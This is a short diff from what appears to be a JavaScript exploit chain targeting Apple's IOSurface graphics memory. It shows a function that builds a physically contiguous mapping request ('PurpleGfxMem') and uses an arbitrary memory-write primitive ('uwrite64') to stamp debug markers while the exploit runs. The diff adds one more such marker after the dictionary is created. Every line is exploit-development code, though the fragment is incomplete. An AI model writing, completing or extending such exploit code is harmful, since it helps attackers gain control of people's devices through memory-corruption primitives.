@@ -947,8 +947,9 @@
     fclose(fd);
   }
   function create_physically_contiguous_mapping(port, address, size) {
-    uwrite64(_marker_surface + 0x3F08n, 0x43504d3031000000n); // "CPM01\0\0\0" — function entered
+    uwrite64(_marker_surface + 0x3F08n, 0x43504d3031000000n); // "CPM01\0\0\0"
     let dict = CFDictionaryCreateMutable(kCFAllocatorDefault, 0n, kCFTypeDictionaryKeyCallBacks, kCFTypeDictionaryValueCallBacks);
+    uwrite64(_marker_surface + 0x3F08n, 0x43504d3031610000n); // "CPM1a\0\0" — after dict create
     let cf_number = CFNumberCreate(kCFAllocatorDefault, 9n, get_bigint_addr(size));
     res = CFDictionarySetValue(dict, kIOSurfaceAllocSize, cf_number);
     let cfstring = create_cfstring(get_cstring("PurpleGfxMem"));
